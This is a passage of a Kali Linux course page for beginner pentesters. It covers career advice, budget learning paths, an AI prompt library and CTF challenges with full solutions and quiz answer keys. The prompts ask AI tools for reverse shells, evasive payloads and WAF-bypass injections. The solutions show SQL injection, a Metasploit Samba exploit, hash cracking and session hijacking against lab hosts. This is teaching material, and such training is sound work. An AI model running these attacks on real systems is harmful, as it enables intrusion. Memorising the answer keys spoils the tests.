+<h3>Communication — The #1 Career Multiplier</h3>
+<table><thead><tr><th>Scenario</th><th>Bad Communication</th><th>Good Communication</th></tr></thead><tbody><tr><td><strong>Explaining to executives</strong></td><td>"CVE-2024-5678 with CVSS 9.8 due to deserialization..."</td><td>"A hacker could take full control of our customer database in 10 minutes. Here's how we fix it."</td></tr><tr><td><strong>Job interview</strong></td><td>"I know Metasploit, Burp, Nmap..."</td><td>"I help organizations understand their attack surface. Here's an example..."</td></tr></tbody></table>
+
+<h4>The BLUF Method (Bottom Line Up Front)</h4>
+<p>❌ <strong>WRONG:</strong> "So we ran the scan and it took 3 hours and we found 47 vulnerabilities..."<br>
+✅ <strong>RIGHT:</strong> "We need to patch 3 critical vulnerabilities immediately. Here's the detail..."</p>
+
+<h3>The OODA Loop — Decision Framework</h3>
+<div class="pre-header">text</div>
+<pre><code>1. OBSERVE → What's actually happening?
+2. ORIENT  → What's the context? What tools do I know?
+3. DECIDE  → What's my best course of action?
+4. ACT     → Execute, then loop back to OBSERVE</code></pre>
+
+<h3>Building Your Personal Brand</h3>
+<table><thead><tr><th>Platform</th><th>What to Share</th></tr></thead><tbody><tr><td><strong>GitHub</strong></td><td>Scripts, tools, CTF write-ups</td></tr><tr><td><strong>LinkedIn</strong></td><td>"I learned X today" — document your journey</td></tr><tr><td><strong>Blog/Medium</strong></td><td>Detailed technical write-ups</td></tr><tr><td><strong>Twitter/X</strong></td><td>Engage with #infosec community</td></tr><tr><td><strong>CTFtime</strong></td><td>CTF competition history</td></tr></tbody></table>
+
+<hr>
+<h2>🔨 Part 2: Practice</h2>
+<h3>Lab 8.1: Explain Technical Concepts to Different Audiences</h3>
+<p><strong>EXERCISE:</strong> Write three explanations of any cyber concept:</p>
+<ol><li><strong>For a 10-year-old</strong> — analogies, no jargon</li><li><strong>For a non-technical manager</strong> — business impact</li><li><strong>For a technical colleague</strong> — specific, actionable</li></ol>
+
+<h3>Lab 8.2: Create Your Learning Log</h3>
+<div class="pre-header">markdown</div>
+<pre><code># Cybersecurity Learning Log — [DATE]
+**Concept:** [What you studied]
+**Key Insights:** [3 bullet points]
+**Commands Learned:** [Notable commands]
+**Mistakes Made:** [What went wrong]
+**Questions:** [Things to research]
+**AI Prompts That Helped:** [Prompts you used]</code></pre>
+
+<hr>
+<h2>🤖 Part 3: AI as Your Career Coach</h2>
+<details><summary>Prompt: Resume Builder</summary><div class="details-content"><p><em>Rewrite my resume for a [JOB TITLE] position. Background: [EDUCATION, CERTS, SKILLS, PROJECTS]. Make quantifiable, action-oriented, cybersecurity-relevant.</em></p></div></details>
+<details><summary>Prompt: Interview Coach</summary><div class="details-content"><p><em>Conduct a mock technical interview for a [ROLE] position. Ask 5 technical + 2 behavioral questions, one at a time. Give feedback after each.</em></p></div></details>
+<details><summary>Prompt: Career Path Advisor</summary><div class="details-content"><p><em>Based on my interests (pentesting, web security, IR) and skill level (beginner), map 3 career paths with salaries, certs in order, companies, and 12-month timeline.</em></p></div></details>
+<details><summary>Prompt: Personal Brand Strategist</summary><div class="details-content"><p><em>Create a 90-day plan for building my cybersecurity brand: LinkedIn posts, GitHub projects, blog post ideas, community engagement.</em></p></div></details>
+
+<h2>📋 Module 08 Checklist</h2>
+<ul class="checklist"><li>Can explain a technical vulnerability to a non-technical person</li><li>Written at least one CTF write-up and published it</li><li>Created a learning log and maintained it for 2+ weeks</li><li>Practiced interview questions out loud</li><li>Updated LinkedIn profile to reflect cybersecurity learning</li><li>Created a GitHub repository for security scripts</li><li>Used AI for mock interviews at least 3 times</li><li>Understand the OODA Loop and BLUF method</li></ul>
+</section>
+
+<!-- ============================================================ -->
+<!-- MODULE 09 -->
+<!-- ============================================================ -->
+<section class="module-section" id="m09">
+<div class="module-header"><h1>Module 09: Learning Paths by Budget</h1><div class="module-meta"><span class="meta-tag meta-time">⏱️ 15 min</span><span class="meta-tag meta-level">📊 Strategy</span><span class="meta-tag meta-category">🗺️ Planning</span></div></div>
+
+<h2>🗺️ Path Selector</h2>
+<div style="display:grid;grid-template-columns:repeat(auto-fill,minmax(200px,1fr));gap:1rem;margin-bottom:2rem">
+    <div class="card"><div class="card-header">🆓 FREE PATH</div><p><strong>$0 total</strong><br>• Student<br>• Budget-constrained<br>• Self-motivated<br>3-6 months to competency</p></div>
+    <div class="card"><div class="card-header">💰 LOW-COST PATH</div><p><strong><$300 total</strong><br>• IT professional<br>• Some disposable $<br>• Wants structure<br>2-4 months</p></div>
+    <div class="card"><div class="card-header">🚀 PRO PATH</div><p><strong>$1,000+/yr</strong><br>• Career change<br>• Serious about hiring<br>• Wants certifications<br>1-3 months</p></div>
+</div>
+
+<h2>🆓 Free Path ($0 Total)</h2>
+<table><thead><tr><th>Category</th><th>Tool</th><th>Alternative</th></tr></thead><tbody><tr><td><strong>OS</strong></td><td>Kali Linux VM</td><td>Parrot OS</td></tr><tr><td><strong>Practice Labs</strong></td><td>TryHackMe (free rooms)</td><td>HackTheBox (free tier)</td></tr><tr><td><strong>Web Testing</strong></td><td>Burp Suite Community</td><td>OWASP ZAP</td></tr><tr><td><strong>Vuln Scanning</strong></td><td>OpenVAS, Nikto</td><td>Nmap NSE</td></tr><tr><td><strong>Exploitation</strong></td><td>Metasploit Community</td><td>searchsploit</td></tr><tr><td><strong>AI Assistant</strong></td><td>ChatGPT Free, Claude Free</td><td>Ollama (local)</td></tr><tr><td><strong>Courses</strong></td><td>SANS Cyber Aces, PortSwigger Academy</td><td>Metasploit Unleashed</td></tr></tbody></table>
+
+<h3>Free Path Weekly Schedule</h3>
+<table><thead><tr><th>Weeks</th><th>Focus</th></tr></thead><tbody><tr><td>1-2</td><td>Setup Kali VM, Linux basics</td></tr><tr><td>3-4</td><td>Networking fundamentals, Python</td></tr><tr><td>5-6</td><td>Reconnaissance, OSINT, Nmap</td></tr><tr><td>7-8</td><td>Vulnerability scanning, CVE research</td></tr><tr><td>9-10</td><td>Web app security, Burp, SQLMap</td></tr><tr><td>11-12</td><td>Metasploit, exploitation basics</td></tr><tr><td>13-14</td><td>Password cracking, Wi-Fi</td></tr><tr><td>15-16</td><td>Wireshark, forensics, reporting</td></tr></tbody></table>
+<p><strong>EACH DAY:</strong> 30-60 min hands-on | <strong>EACH WEEK:</strong> Soft skills practice | <strong>EACH MODULE:</strong> AI acceleration</p>
+
+<h2>💰 Low-Cost Path (<$300 Total)</h2>
+<h3>Smart Investments</h3>
+<table><thead><tr><th>Investment</th><th>Cost</th><th>Why Worth It</th></tr></thead><tbody><tr><td><strong>TryHackMe Premium</strong></td><td>$10-14/mo</td><td>Guided learning paths, full rooms</td></tr><tr><td><strong>HackTheBox VIP</strong></td><td>$14/mo</td><td>Retired machines + walkthroughs</td></tr><tr><td><strong>Udemy Courses</strong></td><td>$12-20</td><td>Structured videos for tough topics</td></tr><tr><td><strong>Books (2-3)</strong></td><td>$60-90</td><td>Hacker Playbook, Web App Hacker's Handbook</td></tr></tbody></table>
+
+<h3>Low-Cost Certification Path</h3>
+<div class="pre-header">text</div>
+<pre><code>1. CompTIA Security+     (~$250 with student discount)
+2. eJPT (eLearnSecurity) (~$200 — includes training + exam!)
+3. PNPT (TCM Security)   (~$300 — highly practical)
+TOTAL WITH DISCOUNTS: ~$500-700 for 3 certifications</code></pre>
+
+<h2>🚀 Pro Path ($1,000+/yr)</h2>
+<h3>Pro Certification Pipeline</h3>
+<div class="pre-header">text</div>
+<pre><code>PHASE 1: Foundation
+├── CompTIA Network+ (optional)
+└── CompTIA Security+ ($400)
+
+PHASE 2: Practical Pentesting
+├── eJPT ($200) — Quick win, first practical cert
+├── OSCP / PEN-200 ($1,599) — Gold standard
+└── PNPT ($300) — Practical alternative
+
+PHASE 3: Specialization
+├── Web: OSWE ($1,199+) or PortSwigger BSCP ($99)
+├── Red Team: CRTO ($400) or SANS SEC565 ($7,000+)
+├── Cloud: AWS Security + Azure Security
+└── Management: CISSP ($749)</code></pre>
+
+<h2>💡 AI Tools by Budget</h2>
+<table><thead><tr><th>AI Tool</th><th>Free Path</th><th>Low-Cost</th><th>Pro</th></tr></thead><tbody><tr><td><strong>ChatGPT</strong></td><td>✅ Free</td><td>✅ Plus $20/mo</td><td>✅ Enterprise</td></tr><tr><td><strong>Claude</strong></td><td>✅ Free</td><td>✅ Pro $20/mo</td><td>✅ Team</td></tr><tr><td><strong>GitHub Copilot</strong></td><td>✅ Free* students</td><td>✅ $10/mo</td><td>✅ Business</td></tr><tr><td><strong>Local LLMs</strong></td><td>✅ Ollama (free)</td><td>✅ Ollama</td><td>✅ Powerful GPU</td></tr></tbody></table>
+
+<h2>🏁 Next Steps After This Course</h2>
+<div style="display:grid;grid-template-columns:repeat(auto-fill,minmax(200px,1fr));gap:1rem">
+    <div class="card"><div class="card-header">🛡️ Get a Job</div><p>Focus certs + portfolio + LinkedIn. Target Jr. SOC Analyst or Jr. Pentester.</p></div>
+    <div class="card"><div class="card-header">🐛 Bug Bounty</div><p>Master web security. Practice on HackerOne/Bugcrowd targets.</p></div>
+    <div class="card"><div class="card-header">🔵 Blue Team</div><p>Focus Modules 03 & 07. Pursue GCIA/GCFA. Build a SIEM lab.</p></div>
+    <div class="card"><div class="card-header">📚 Teach Others</div><p>Write detailed blog posts. Start YouTube. Create CTF challenges.</p></div>
+</div>
+
+<blockquote><strong>Final Thought:</strong> Cybersecurity is not about knowing everything — it's about knowing how to figure things out. Your ability to LEARN, ADAPT, and COMMUNICATE is your only permanent advantage. Use AI to supercharge all three.</blockquote>
+</section>
+
+<!-- ============================================================ -->
+<!-- APPENDIX: AI PROMPT LIBRARY -->
+<!-- ============================================================ -->
+<section class="module-section" id="ai">
+<div class="module-header"><h1>🎯 AI Prompt Library: Cybersecurity Learning Accelerator</h1><div class="module-meta"><span class="meta-tag meta-level">🎯 Reference</span><span class="meta-tag meta-category">🤖 30+ Prompts</span></div></div>
+
+<div class="callout callout-info"><strong>📋 How to Use:</strong> FIND your use case → COPY the prompt → CUSTOMIZE [BRACKETED TEXT] → PASTE into ChatGPT/Claude → ITERATE with "Explain that differently" or "Give me more examples"</div>
+
+<h2>🧠 Concept Explanation Prompts</h2>
+<details><summary>Explain Like I'm Five</summary><div class="details-content"><p><em>Explain [CONCEPT] to me like I'm 12 years old. Use a simple real-world analogy. Then explain it at an intermediate level for someone studying cybersecurity.</em></p></div></details>
+<details><summary>Socratic Tutor Mode</summary><div class="details-content"><p><em>I want to learn [TOPIC]. Act as my Socratic tutor. Break it into 5 steps. After each step, ask me a question to check understanding before moving on.</em></p></div></details>
+<details><summary>Compare & Contrast</summary><div class="details-content"><p><em>Compare [TOOL A] and [TOOL B] in a table: primary purpose, when to use, key features, learning curve (1-10), best for beginners?, limitations, real-world command example.</em></p></div></details>
+
+<h2>🔍 Reconnaissance & OSINT Prompts</h2>
+<details><summary>Nmap Output Decoder</summary><div class="details-content"><p><em>You are a penetration tester. Analyze this Nmap output: what each open service is, which are suspicious, what vulnerabilities to investigate first, next 3 recon steps. [PASTE NMAP]</em></p></div></details>
+<details><summary>OSINT Checklist Generator</summary><div class="details-content"><p><em>Create a comprehensive OSINT checklist for [COMPANY/DOMAIN]. Include: domain intelligence, tech stack, employee discovery, cloud storage, code repos, social media, historical data. For each step, provide exact tool/command.</em></p></div></details>
+
+<h2>💉 Exploitation & Pentesting Prompts</h2>
+<details><summary>Vulnerability to Exploit Path</summary><div class="details-content"><p><em>I found [SERVICE/VERSION] on [PORT]. Provide: all known vulnerabilities, most reliable Metasploit module, manual exploitation method, prerequisites, what to check if exploit fails.</em></p></div></details>
+<details><summary>Privilege Escalation Strategy</summary><div class="details-content"><p><em>Low-priv shell on [Linux/Windows]. OS: [uname], User: [whoami], Sudo: [sudo -l], SUID: [find output]. Top 3 escalation paths with exact commands, tools to download, most likely path.</em></p></div></details>
+<details><summary>Payload Crafting Assistant</summary><div class="details-content"><p><em>Generate payloads for [reverse/bind/web shell]. Target OS: [Linux/Windows/macOS]. Constraints: [no netcat/limited chars/firewall/AV]. Provide simplest, stealthier, one-liner, and Metasploit versions.</em></p></div></details>
+<details><summary>Metasploit Module Finder</summary><div class="details-content"><p><em>Based on this scan, find Metasploit exploits. For each: exact module path, required options, recommended payload, expected result, success rate. [PASTE NMAP SCAN]</em></p></div></details>
+
+<h2>🕸️ Web Application Prompts</h2>
+<details><summary>HTTP Request Analysis</summary><div class="details-content"><p><em>Analyze this Burp request: injection points, OWASP Top 10 categories, interesting headers, session weaknesses, payloads to try. [PASTE REQUEST]</em></p></div></details>
+<details><summary>Payload Library Generator</summary><div class="details-content"><p><em>Generate 20 [SQLi/XSS/CMDi/XXE/SSRF] payloads: include WAF bypass, blind variants, multiple DBMS. Format: payload | context | expected result.</em></p></div></details>
+<details><summary>API Security Test Plan</summary><div class="details-content"><p><em>Create a REST API security test plan: auth testing, authorization (IDOR), input validation, rate limiting, API-specific (mass assignment, GraphQL injection), tools (Postman, Burp). Include exact requests.</em></p></div></details>
+
+<h2>🔐 Password & Hash Prompts</h2>
+<details><summary>Hash Identifier & Cracking Strategy</summary><div class="details-content"><p><em>Identify this hash type: [PASTE HASH]. Provide Hashcat mode (-m), command with recommended attack mode + wordlist, John command, salting check, estimated cracking time on RTX 3080.</em></p></div></details>
+<details><summary>Custom Wordlist Generator</summary><div class="details-content"><p><em>Generate targeted wordlist for: Company [NAME], Founded [YEAR], Products [NAMES], Location [CITY]. Include name variations, product+years, seasons+years, sports teams, leetspeak, 50+ entries.</em></p></div></details>
+
+<h2>📊 Analysis & Reporting Prompts</h2>
+<details><summary>Scanner Output Triage</summary><div class="details-content"><p><em>Analyze this scanner output. Group by CVSS, identify false positives, top 3 to fix today, noise to ignore, what's missing. [PASTE SCANNER OUTPUT]</em></p></div></details>
+<details><summary>Professional Finding Writer</summary><div class="details-content"><p><em>Transform raw notes into professional finding: Executive Summary, Technical Description, Business Impact, Step-by-Step Reproduction, Remediation (with commands/configs), References. [PASTE RAW NOTES]</em></p></div></details>
+<details><summary>Pentest Report Outline</summary><div class="details-content"><p><em>Create pentest report outline following SANS methodology: Executive Summary, Methodology, Finding format (template), Risk rating, Appendices. Include boilerplate for scope, limitations, confidentiality.</em></p></div></details>
+
+<h2>🎓 Learning & Study Prompts</h2>
+<details><summary>Personalized Study Plan</summary><div class="details-content"><p><em>Create a [X]-week study plan for [TOPIC]. My background: [LEVEL], Time: [X hrs/day], Style: [videos/reading/hands-on], Goal: [exam/skill/job], Budget: [free/$X]. Daily topics with resources, labs, checkpoints.</em></p></div></details>
+<details><summary>Knowledge Gap Analyzer</summary><div class="details-content"><p><em>Test my knowledge of [TOPIC]. Ask 10 questions starting easy. After each, tell me if right, explain correct answer, note related concepts. End with score and personalized study plan for weak areas.</em></p></div></details>
+<details><summary>CTF Challenge Coach</summary><div class="details-content"><p><em>I'm stuck on this CTF challenge. DON'T give me the solution. Ask 3 leading questions, suggest 2 tools I haven't tried, give a hint that narrows the problem without solving it. [DESCRIBE CHALLENGE + WHAT YOU TRIED]</em></p></div></details>
+
+<h2>💼 Career & Soft Skills Prompts</h2>
+<details><summary>Resume Tailoring</summary><div class="details-content"><p><em>Rewrite my resume for a [JOB TITLE] at [COMPANY TYPE]. Make bullets quantifiable, action-oriented, ATS-friendly. Suggest 3 projects based on job description. [PASTE CURRENT BULLETS]</em></p></div></details>
+<details><summary>Mock Interview</summary><div class="details-content"><p><em>You're a senior [ROLE] interviewing me. Full mock interview: "Tell me about yourself" + 5 technical + 2 behavioral + 1 scenario. After each: score (1-10), what was good, what to improve, model answer.</em></p></div></details>
+<details><summary>Career Roadmap</summary><div class="details-content"><p><em>Based on my profile: [current role, skills, interests, certs, 12-month goal], provide 3 job titles, skills needed, certification path (ordered with costs), projects that impress, companies, salary ranges.</em></p></div></details>
+
+<h2>⚡ Quick Daily AI Shortcuts</h2>
+<div class="pre-header">text</div>
+<pre><code>"Explain this error: [PASTE ERROR]"
+"Give the tcpdump filter for [TRAFFIC TYPE]"
+"Convert this bash to Python: [PASTE SCRIPT]"
+"List 5 ways to test [VULNERABILITY] manually with exact commands"
+"What's the Metasploit module for [CVE]? Full workflow."
+"Generate a reverse shell one-liner for [OS]. My IP: [IP], Port: [PORT]."
+"Review this iptables rule: [RULE]. What does it do? Security issues?"
+"Write a Python script that [DESCRIBE SECURITY TASK]. Include error handling."</code></pre>
+
+<h2>🔒 AI Safety & Ethics Guidelines</h2>
+<table><thead><tr><th>DO ✅</th><th>DON'T ❌</th></tr></thead><tbody><tr><td>Anonymize IPs, domains, personal data before sharing</td><td>Paste client data, real passwords, or hashes into public AI</td></tr><tr><td>Use isolated lab environments for testing payloads</td><td>Run AI-generated exploits without understanding them</td></tr><tr><td>Verify AI-generated commands before running as root</td><td>Use AI to generate malicious content for unauthorized targets</td></tr><tr><td>Ask "why" when AI suggests an approach</td><td>Trust AI vulnerability assessments without verification</td></tr><tr><td>Use local LLMs (Ollama) for sensitive data</td><td>Share pentest reports with client PII with AI</td></tr></tbody></table>
+
+<blockquote><strong>💡 Pro Tip:</strong> Save your most effective prompts in a personal document. Your prompt library will become one of your most valuable professional assets.</blockquote>
+</section>
+
+<!-- ============================================================ -->
+<!-- APPENDIX: CTF CHALLENGE ARENA -->
+<!-- ============================================================ -->
+<section class="module-section" id="ctf">
+<div class="module-header"><h1>🏴 CTF Challenge Arena: Kali Linux Edition</h1><div class="module-meta"><span class="meta-tag meta-level">🏆 21 Challenges</span><span class="meta-tag meta-category">🎯 8,050 Max Pts</span></div></div>
+
+<blockquote><strong>21 hands-on Capture The Flag challenges aligned to each course module.</strong> Three difficulty tiers: 🌱 Beginner → ⚔️ Intermediate → 💀 Advanced. Each challenge includes scenario, objectives, 4 progressive hints, and full solution path.</blockquote>
+
+<h2>📊 Challenge Matrix</h2>
+<table><thead><tr><th>Module</th><th>🌱 Beginner (100 pts)</th><th>⚔️ Intermediate (250 pts)</th><th>💀 Advanced (500 pts)</th></tr></thead><tbody><tr><td><strong>M01</strong> Foundations</td><td>B01: The Lost Key</td><td>I01: Permission Maze</td><td>A01: The Hidden Service</td></tr><tr><td><strong>M02</strong> Recon</td><td>B02: Who Owns This?</td><td>I02: Silent Enumeration</td><td>A02: The Ghost Network</td></tr><tr><td><strong>M03</strong> Vuln Analysis</td><td>B03: Scanner Says What?</td><td>I03: False Flag</td><td>A03: Zero-Day Hunt</td></tr><tr><td><strong>M04</strong> Web App</td><td>B04: Login Bypass</td><td>I04: Cookie Monster</td><td>A04: Blind Trust</td></tr><tr><td><strong>M05</strong> Exploitation</td><td>B05: First Blood</td><td>I05: Pivot King</td><td>A05: Root of All Evil</td></tr><tr><td><strong>M06</strong> Passwords</td><td>B06: Hash Hunter</td><td>I06: The Great Crack-Off</td><td>A06: Ghost in the Air</td></tr><tr><td><strong>M07</strong> Defense</td><td>B07: Packet Detective</td><td>I07: Deleted but Not Gone</td><td>A07: The Breach Timeline</td></tr></tbody></table>
+
+<h2>🏆 Scoring & Ranks</h2>
+<table><thead><tr><th>Rank</th><th>Points</th><th>Title</th></tr></thead><tbody><tr><td>🟢</td><td>0-700</td><td>Script Kiddie</td></tr><tr><td>🔵</td><td>701-2,100</td><td>Security Analyst</td></tr><tr><td>🟣</td><td>2,101-4,200</td><td>Penetration Tester</td></tr><tr><td>🟠</td><td>4,201-7,350</td><td>Senior Pentester</td></tr><tr><td>🔴</td><td>7,351+</td><td>Red Team Operator</td></tr></tbody></table>
+
+<h2>🌱 Beginner Challenges (100 pts each)</h2>
+
+<h3>B01: The Lost Key <span class="badge-free" style="margin-left:0.5rem">Linux</span></h3>
+<p><strong>Scenario:</strong> Find a hidden base64-encoded key, decode it, locate and run the script it points to. <em>Tools: find, cat, base64, chmod.</em></p>
+<details><summary>🔍 Hint 1</summary><div class="details-content">Files starting with a dot are hidden. Use <code>ls -la</code> to see them.</div></details>
+<details><summary>🔍 Hint 2</summary><div class="details-content"><code>find /home/challenge -name ".*" -type f</code></div></details>
+<details><summary>🔍 Hint 3</summary><div class="details-content"><code>cat file | base64 -d</code> decodes the content.</div></details>
+<details><summary>✅ Solution</summary><div class="details-content"><pre><code>find /home/challenge -name ".secret_key" -type f
+cat /home/challenge/.secret_key | base64 -d
+chmod +x /opt/scripts/unlock.sh && /opt/scripts/unlock.sh
+# Flag: CTF{l1nux_n4v1g4t10n_m4st3r}</code></pre></div></details>
+
+<h3>B04: Login Bypass <span class="badge-free" style="margin-left:0.5rem">Web</span></h3>
+<p><strong>Scenario:</strong> Bypass a login form using SQL injection. The query is: <code>SELECT * FROM users WHERE username='INPUT' AND password='INPUT'</code>.</p>
+<details><summary>🔍 Hint 1</summary><div class="details-content">In SQL, <code>--</code> starts a comment. Try making the password check a comment.</div></details>
+<details><summary>🔍 Hint 2</summary><div class="details-content">Try <code>admin'</code> in username. If you get a SQL error → injection confirmed!</div></details>
+<details><summary>🔍 Hint 3</summary><div class="details-content">Username: <code>admin' --</code> (space after --), Password: anything.</div></details>
+<details><summary>✅ Solution</summary><div class="details-content"><pre><code>Username: admin' -- 
+Password: anything
+# Query becomes: SELECT * FROM users WHERE username='admin' --' AND password='anything'
+# Everything after -- is ignored!
+# Flag: CTF{sql_1nj3ct10n_byp4ss_m4st3r}</code></pre></div></details>
+
+<h3>B05: First Blood <span class="badge-free" style="margin-left:0.5rem">Exploit</span></h3>
+<p><strong>Scenario:</strong> Exploit Metasploitable's Samba service using Metasploit to get a root shell and read <code>/root/flag.txt</code>.</p>
+<details><summary>✅ Solution</summary><div class="details-content"><pre><code>msfconsole
+use exploit/multi/samba/usermap_script
+set RHOSTS 192.168.56.101; set LHOST 192.168.56.1
+set RPORT 139; run
+whoami  # → root
+cat /root/flag.txt
+# Flag: CTF{f1rst_m3t4spl01t_3xpl01t}</code></pre></div></details>
+
+<h3>B06: Hash Hunter <span class="badge-free" style="margin-left:0.5rem">Cracking</span></h3>
+<p><strong>Scenario:</strong> Crack an MD5 hash using John the Ripper or Hashcat with the rockyou wordlist.</p>
+<details><summary>✅ Solution</summary><div class="details-content"><pre><code>echo "victim:2ab96390c7dbe3439de74d0c9b0b1767" > hash.txt
+john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt
+john --show hash.txt
+# Flag: CTF{hunter2}</code></pre></div></details>
+
+<h2>⚔️ Intermediate Challenges (250 pts each)</h2>
+
+<h3>I01: Permission Maze <span class="badge-paid" style="margin-left:0.5rem">Linux</span></h3>
+<p><strong>Scenario:</strong> 4 users each hold a flag piece. Navigate Linux permissions, SUID binaries, and group memberships to assemble the full flag.</p>
+<details><summary>✅ Quick Solution</summary><div class="details-content"><pre><code># Alice's piece (security group): cat /home/alice/flag_part1.txt
+# Bob's piece (via SUID): /usr/local/bin/read_bob_flag
+# Carol's piece (shared group as dave): cat /home/carol/flag_part3.txt
+# Dave's piece (world-exec): /home/dave/get_flag.sh
+# Flag: CTF{p3rm1ss10n_m4z3_m4st3r_1n_l1nux}</code></pre></div></details>
+
+<h3>I04: Cookie Monster <span class="badge-paid" style="margin-left:0.5rem">Web</span></h3>
+<p><strong>Scenario:</strong> A web app uses sequential session tokens. Hijack an admin session by manipulating your cookie value.</p>
+<details><summary>✅ Quick Solution</summary><div class="details-content"><pre><code># 1. Login as user1 → cookie: session=1002
+# 2. In Burp Repeater, change cookie to session=1001
+# 3. GET /admin → FLAG: CTF{c00k13_m0nst3r_s35510n_h1j4ck}</code></pre></div></details>
+
+<h3>I05: Pivot King <span class="badge-paid" style="margin-left:0.5rem">Exploit</span></h3>
+<p><strong>Scenario:</strong> Compromise Host A, discover an internal network, and pivot through it to attack Host B.</p>
+<details><summary>✅ Quick Solution</summary><div class="details-content"><pre><code># 1. Get Meterpreter on Host A
+# 2. ifconfig → discover 172.16.0.10 (internal interface)
+# 3. background → use post/multi/manage/autoroute
+# 4. set SESSION 1; set SUBNET 172.16.0.0/24; run
+# 5. Scan + exploit Host B through the pivot
+# Flag: CTF{p1v0t_k1ng_l4t3r4l_m0v3m3nt}</code></pre></div></details>
+
+<h2>💀 Advanced Challenges (500 pts each)</h2>
+
+<h3>A01: The Hidden Service <span class="badge-pro" style="margin-left:0.5rem">Linux</span></h3>
+<p><strong>Scenario:</strong> A compromised server has a hidden backdoor that masks its process, communicates via ICMP covert channel, and persists through systemd. Find and neutralize it.</p>
+<details><summary>✅ Quick Solution</summary><div class="details-content"><pre><code># 1. Check network connections: ss -tulpn (finds hidden processes)
+# 2. Check unusual systemd services: systemctl list-units --type=service
+# 3. Inspect /usr/local/sbin/systemd-helper → ICMP covert channel
+# 4. Check /etc/backdoor_config → "active"
+# 5. Decode ICMP payload: xxd -r -p
+# Flag: CTF{h1dd3n_pr0c3ss_dns_tunn3l}</code></pre></div></details>
+
+<h3>A04: Blind Trust <span class="badge-pro" style="margin-left:0.5rem">Web</span></h3>
+<p><strong>Scenario:</strong> Discover a hidden API endpoint, exploit blind SQL injection in a date parameter, extract the admin password hash character by character, crack it, and access the admin panel.</p>
+<details><summary>✅ Quick Solution</summary><div class="details-content"><pre><code># 1. Fuzz for endpoints → /api/admin/users (403 exists!)
+# 2. Blind SQLi in /api/report?from=: ' OR 1=1-- vs ' OR 1=2--
+# 3. Extract hash char-by-char using boolean blind
+# 4. Crack hash → construct X-Admin-Token
+# 5. Access admin endpoint → Flag: CTF{bl1nd_sql1_t1m3_b4s3d_3xtr4ct10n}</code></pre></div></details>
+
+<h3>A05: Root of All Evil <span class="badge-pro" style="margin-left:0.5rem">Exploit</span></h3>
+<p><strong>Scenario:</strong> Chain three vulnerabilities: PATH hijacking a SUID binary → escalate to a different user → exploit a writable cron job → root.</p>
+<details><summary>✅ Quick Solution</summary><div class="details-content"><pre><code># www-data → [PATH hijack SUID /usr/local/bin/status_check] → webadmin
+# webadmin  → [write /opt/maintenance/custom.sh] → root (cron executes it)
+# Flag: CTF{pr1v3sc_ch41n_su1d_cr0n_r00t}</code></pre></div></details>
+
+<h3>A07: The Breach Timeline <span class="badge-pro" style="margin-left:0.5rem">Forensics</span></h3>
+<p><strong>Scenario:</strong> Given a PCAP, disk image, and memory dump, reconstruct the complete attack timeline from initial compromise to data exfiltration.</p>
+<details><summary>✅ Quick Solution</summary><div class="details-content"><pre><code># PCAP: Find initial SQLi at 14:32:05 → web shell upload at 14:35:22
+# Disk: Recover shell.php, backdoor binary, .attacker_flag
+# Memory: Find backdoor process (PID 2345) + C2 connection
+# Timeline reconstructs: SQLi → web shell → backdoor → privesc → loot
+# Flag: CTF{t1m3l1n3_r3c0nstruct10n_m4st3r}</code></pre></div></details>
+
+<h2>📊 Scoring Summary</h2>
+<table><thead><tr><th>Level</th><th>Challenges</th><th>Points Each</th><th>Total</th></tr></thead><tbody><tr><td>🌱 Beginner</td><td>7</td><td>100</td><td>700</td></tr><tr><td>⚔️ Intermediate</td><td>7</td><td>250</td><td>1,750</td></tr><tr><td>💀 Advanced</td><td>7</td><td>500</td><td>3,500</td></tr><tr><td><strong>TOTAL</strong></td><td><strong>21</strong></td><td>—</td><td><strong>8,050</strong></td></tr></tbody></table>
+
+<div class="callout callout-tip"><strong>⚡ Pro Tip:</strong> Don't just read the solutions — attempt each challenge first. The learning happens in the struggle. Hints are there to prevent complete frustration, not to shortcut the process.</div>
+<div class="callout callout-purple"><strong>🤖 AI-Assisted CTF Strategy:</strong> When stuck, try: <em>"I'm working on [TOPIC] challenge. I've tried [X, Y, Z]. Without giving the answer, what approach should I consider next?"</em></div>
+</section>
+
+<!-- ============================================================ -->
+<!-- APPENDIX: QUIZ ANSWER KEYS -->
+<!-- ============================================================ -->
+<section class="module-section" id="quiz">
+<div class="module-header"><h1>📝 Assessment Quizzes — Answer Keys</h1><div class="module-meta"><span class="meta-tag meta-level">📊 90 Questions</span><span class="meta-tag meta-category">🎯 9 Modules</span></div></div>
+
+<p>90 multiple-choice questions across 9 modules. For the interactive quiz with scoring, visit the <a href="modules/quiz.html">online quiz page</a>. Below are the answer keys for self-grading.</p>
+
+<h2>📊 Quick Answer Key</h2>
+
+<h3>Module 01: Foundations</h3>
+<table><thead><tr><th>Q</th><th>1</th><th>2</th><th>3</th><th>4</th><th>5</th><th>6</th><th>7</th><th>8</th><th>9</th><th>10</th></tr></thead><tbody><tr><td><strong>A</strong></td><td>A</td><td>B</td><td>B</td><td>C</td><td>B</td><td>C</td><td>C</td><td>C</td><td>D</td><td>C</td></tr></tbody></table>
+
+<h3>Module 02: Reconnaissance</h3>
+<table><thead><tr><th>Q</th><th>1</th><th>2</th><th>3</th><th>4</th><th>5</th><th>6</th><th>7</th><th>8</th><th>9</th><th>10</th></tr></thead><tbody><tr><td><strong>A</strong></td><td>A</td><td>C</td><td>B</td><td>D</td><td>B</td><td>A</td><td>C</td><td>D</td><td>B</td><td>B</td></tr></tbody></table>
+
+<h3>Module 03: Vulnerability Analysis</h3>
+<table><thead><tr><th>Q</th><th>1</th><th>2</th><th>3</th><th>4</th><th>5</th><th>6</th><th>7</th><th>8</th><th>9</th><th>10</th></tr></thead><tbody><tr><td><strong>A</strong></td><td>D</td><td>A</td><td>C</td><td>B</td><td>B</td><td>D</td><td>A</td><td>B</td><td>B</td><td>C</td></tr></tbody></table>
+
+<h3>Module 04: Web Application Security</h3>
+<table><thead><tr><th>Q</th><th>1</th><th>2</th><th>3</th><th>4</th><th>5</th><th>6</th><th>7</th><th>8</th><th>9</th><th>10</th></tr></thead><tbody><tr><td><strong>A</strong></td><td>A</td><td>C</td><td>D</td><td>B</td><td>C</td><td>A</td><td>D</td><td>B</td><td>C</td><td>B</td></tr></tbody></table>
+
+<h3>Module 05: Exploitation</h3>
